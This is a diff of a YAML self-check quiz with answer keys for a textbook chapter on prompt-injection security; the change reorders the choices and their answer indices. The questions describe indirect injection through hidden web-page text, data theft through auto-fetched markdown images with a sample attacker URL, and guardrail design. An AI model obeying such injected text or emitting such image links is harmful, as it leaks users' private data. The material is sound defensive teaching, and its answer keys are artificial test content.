@@ -1,28 +1,28 @@
 # Self-check for chapter 13.12. `answer` is the 0-based index of the right choice.
 quiz:
   - q: "A user asks your assistant to summarize a web page. The page contains hidden text telling the assistant to email the user's files to an attacker. What is this?"
-    choices: ["A jailbreak", "Direct prompt injection", "Indirect prompt injection", "Data poisoning of the training set"]
-    answer: 2
+    choices: ["A jailbreak", "Indirect prompt injection", "Direct prompt injection", "Data poisoning of the training set"]
+    answer: 1
     why: "The attacker never talks to the model; the instruction arrives inside content the application retrieved. That is indirect injection (Greshake et al. 2023)."
   - q: "Why can't prompt injection be fixed the way SQL injection was, by escaping input?"
-    choices: ["LLMs are too slow", "The model reads instructions and data in one token stream with no separate channel for commands", "Escaping is not possible in Python", "Attackers use HTTPS"]
-    answer: 1
+    choices: ["LLMs are too slow", "Escaping is not possible in Python", "The model reads instructions and data in one token stream with no separate channel for commands", "Attackers use HTTPS"]
+    answer: 2
     why: "Parameterized queries keep SQL code and data apart. An LLM has no equivalent boundary, so any text can act as an instruction."
   - q: "Your injection classifier detects 99% of attacks in your test set. What should you conclude about deploying an email agent that can send mail?"
-    choices: ["It is safe", "Attackers can retry and rephrase until they hit the 1%, so side-effect tools still need limits or approval", "Raise the threshold until it detects 100%", "Remove the system prompt"]
-    answer: 1
+    choices: ["It is safe", "Raise the threshold until it detects 100%", "Remove the system prompt", "Attackers can retry and rephrase until they hit the 1%, so side-effect tools still need limits or approval"]
+    answer: 3
     why: "A probabilistic filter against an adaptive attacker eventually fails. Capability limits bound what a successful injection can do."
   - q: "A new guardrail blocks every request that contains the word 'ignore'. Which metric reveals what is wrong with it?"
-    choices: ["Violation rate", "False refusal rate", "Latency", "Token count"]
-    answer: 1
+    choices: ["False refusal rate", "Violation rate", "Latency", "Token count"]
+    answer: 0
     why: "Blocking benign requests such as 'ignore my typo' shows up as false refusals. Always report it next to the violation rate."
   - q: "Why is a markdown image in model output a data-exfiltration risk?"
-    choices: ["Images are large", "Many interfaces fetch the image URL automatically on render, sending any data in the URL to its host", "Images can contain viruses", "Markdown is not valid JSON"]
-    answer: 1
+    choices: ["Images are large", "Images can contain viruses", "Many interfaces fetch the image URL automatically on render, sending any data in the URL to its host", "Markdown is not valid JSON"]
+    answer: 2
     why: "An injected instruction can make the model emit ![](https://attacker/?d=secret). Rendering it leaks the secret with no click. Allowlist link hosts."
   - q: "Which change removes a leg of the 'lethal trifecta' for an assistant that reads the web and has access to the user's inbox?"
-    choices: ["A longer system prompt", "Requiring human approval for any outgoing message once web content has been read", "Using a bigger model", "Lowering temperature"]
-    answer: 1
+    choices: ["A longer system prompt", "Using a bigger model", "Lowering temperature", "Requiring human approval for any outgoing message once web content has been read"]
+    answer: 3
     why: "The trifecta is private data, untrusted content and external communication. Gating outbound communication after untrusted input breaks the data-theft path."
   - q: "What does putting a random canary string in your system prompt let you do?"
     choices: ["Encrypt the prompt", "Detect in the output that the system prompt is being leaked", "Prevent all injections", "Speed up caching"]
